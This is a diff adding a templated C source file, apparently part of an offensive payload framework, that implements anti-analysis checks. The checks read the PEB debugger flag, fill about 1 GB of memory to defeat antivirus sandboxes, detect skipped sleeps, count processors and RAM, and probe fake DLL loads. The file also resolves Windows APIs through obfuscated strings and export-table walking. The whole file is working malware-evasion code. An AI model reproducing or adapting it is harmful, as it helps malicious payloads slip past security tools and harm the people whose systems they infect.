@@ -1,0 +1,178 @@
+#!name##Sector_C
+#!itemType##sfile
+#!info##Sector source file.
+#!lang##c
+#!addNameComp##True
+#!Var##SEC_klen##12##Sector encode key length.##int
+#!Var##SEC_rand##3##This is 'Nonce' for encode key.##int
+#!VarOpt##SEC_klen##HIDE##True
+#!VarOpt##SEC_rand##HIDE##True
+#!Var##SEC_malloc##1024##Anti-Sandbox AV parameter.A test using the ‘malloc’ function to fill memory with random data. The value is given in megabytes. The default is 1 GB, or 1024 MB.
+#!preRT##_SECTORSH##NemoShadow##SEC_rand##SEC_klen
+
+
+
+
+{% set _SECTOR_K32 = ["Kernel32.dll", "kernel32.dll", "KERNEL32.dll", "KERNEL32.DLL"] %}
+
+#include "sector.h"
+
+
+{{ _SECTORSH.funcPartData("sector_ekey", _SECTORSH.showKeyHex()) }}
+
+{{ _SECTORSH.funcPartData("sector_str_key", _SECTORSH.showStrKeyHex()) }}
+
+{{_SECTORSH.funcRvaExpTab("sector_food_RvaExpTab")}}
+
+{{_SECTORSH.funcInMemModList("sector_food_ModList")}}
+
+{{_SECTORSH.shadowList(_SECTOR_K32, "sector_food_k32")}}
+
+{{ _SECTORSH.funcPartData("sector_GetActiveProcessorCount",  _SECTORSH.shadowText("GetActiveProcessorCount"))}}
+
+{{ _SECTORSH.funcPartData("sector_GlobalMemoryStatusEx",  _SECTORSH.shadowText("GlobalMemoryStatusEx"))}}
+
+{{ _SECTORSH.funcPartData("sector_GetTickCount",  _SECTORSH.shadowText("GetTickCount"))}}
+
+{{ _SECTORSH.funcPartData("sector_Sleep",  _SECTORSH.shadowText("Sleep"))}}
+
+{{ _SECTORSH.funcPartData("sector_LoadLibraryA",  _SECTORSH.shadowText("LoadLibraryA"))}}
+
+
+// -----------------------------------------------------------------------------------------------------------------------------------------------------
+
+pNEMO_BACKPACK sector_build_bag(void) {
+    srand((unsigned)time(NULL));
+    pNEMO_BACKPACK sector = nemo_MakeEmptyBag(4096, 512);
+    sector->UpdateEkey2(sector_ekey, sector);
+    sector->UpdateStrKey2(sector_str_key, sector);
+    sector->UpdateRaw(sector_food_RvaExpTab, sector->RAW_rva_exp_tab, sector);
+    sector->UpdateRaw(sector_food_ModList, sector->RAW_imem_mod_list, sector);
+    sector->FindRaw(sector_food_k32, sector->RAW_k32, sector);
+
+    return sector;
+}
+
+uint8_t sector_check_debug(pNEMO_BACKPACK sector) {
+    void *peb = sector->GetPEB(sector);
+    uint8_t *check = (char*)peb + 0x02;
+    return *check;
+}
+
+uint8_t sector_malloc_basic(void) {
+    DWORDLONG buff_size = (DWORDLONG)SECTOR_MALLOC_TEST_SIZE * 1024 * 1024;
+    uint16_t *buff = malloc(buff_size);
+    if (!buff) {
+        return 0;
+    }
+    memset(buff, 0, buff_size);
+    for (int i=0; i<SECTOR_MALLOC_TEST_SIZE; i++) {
+        memset((char*)buff + (i * SECTOR_MEGA_BYTE), 0, SECTOR_MEGA_BYTE);
+    }
+    free(buff);
+    return 1;
+}
+
+uint8_t sector_malloc_adv(void) {
+    DWORDLONG buff_size = (DWORDLONG)SECTOR_MALLOC_TEST_SIZE * 1024 * 1024;
+    uint16_t *buff = malloc(buff_size);
+    if (!buff) {
+        return 0;
+    }
+    DWORDLONG e_size = buff_size / sizeof(uint16_t);
+    DWORDLONG index = 0;
+    while (index + SECTOR_MALLOC_PART_SIZE <= e_size) {
+        uint16_t val = rand();
+        memset((char*)buff + index, val, (SECTOR_MALLOC_PART_SIZE / sizeof(uint16_t)));
+        index = index + SECTOR_MALLOC_PART_SIZE;
+    }
+    free(buff);
+    return 1;
+}
+
+DWORD sector_get_proc_count(pNEMO_BACKPACK sector) {
+    void *k32 = sector->FindDll(sector->RAW_k32->raw, sector);
+    if (!k32) {
+        return 0;
+    }
+    NTypeGetActiveProcessorCount gpcount = sector->GetFuncFFood(sector_GetActiveProcessorCount, k32, sector);
+    if (!gpcount) {
+        return 0;
+    }
+    return gpcount();
+}
+
+uint16_t sector_get_memory_mb_info(pNEMO_BACKPACK sector) {
+    void *k32 = sector->FindDll(sector->RAW_k32->raw, sector);
+    if (!k32) {
+        return 0;
+    }
+    NTypeGlobalMemoryStatusEx glob_mem = sector->GetFuncFFood(sector_GlobalMemoryStatusEx, k32, sector);
+    if (!glob_mem) {
+        return 0;
+    }
+    MEMORYSTATUSEX mstat;
+    mstat.dwLength = sizeof(MEMORYSTATUSEX);
+    BOOL result = glob_mem(&mstat);
+    if (result == 0) {
+        return 0;
+    }
+    uint16_t ret_mem = mstat.ullTotalPhys / (1024 * 1024);
+    return ret_mem;
+}
+
+
+uint8_t sector_sleep_attemp(pNEMO_BACKPACK sector, DWORD time_milis) {
+    void *k32 = sector->FindDll(sector->RAW_k32->raw, sector);
+    if (!k32) {
+        return 0;
+    }
+    void (*pause)(DWORD) = sector->GetFuncFFood(sector_Sleep, k32, sector);
+    if (!pause) {
+        return 0;
+    }
+    DWORD (*gtick)(void) = sector->GetFuncFFood(sector_GetTickCount, k32, sector);
+    if (!gtick) {
+        return 0;
+    }
+    DWORD first = gtick();
+    pause(time_milis);
+    DWORD last = gtick();
+    if ((last - first) < time_milis) {
+        return 0;
+    }
+    return 1;
+}
+
+uint8_t sector_fake_loader(pNEMO_BACKPACK sector, char *dll_name) {
+    void *k32 = sector->FindDll(sector->RAW_k32->raw, sector);
+    if (!k32) {
+        return 0;
+    }
+    NTypeLoadLibraryA lla = sector->GetFuncFFood(sector_LoadLibraryA, k32, sector);
+    if (!lla) {
+        return 0;
+    }
+    HINSTANCE dll = lla(dll_name);
+    if (dll != NULL) {
+        return 0;
+    }
+    return 1;
+}
+
+uint8_t sector_fake_loader_loop(pNEMO_BACKPACK sector, char *dll_name) {
+    void *k32 = sector->FindDll(sector->RAW_k32->raw, sector);
+    if (!k32) {
+        return 0;
+    }
+    NTypeLoadLibraryA lla = sector->GetFuncFFood(sector_LoadLibraryA, k32, sector);
+    if (!lla) {
+        return 0;
+    }
+    HINSTANCE dll = lla(dll_name);
+    if (dll != NULL) {
+        sector_fake_loader_loop(sector, dll_name);
+    }
+    return 1;
+}
+
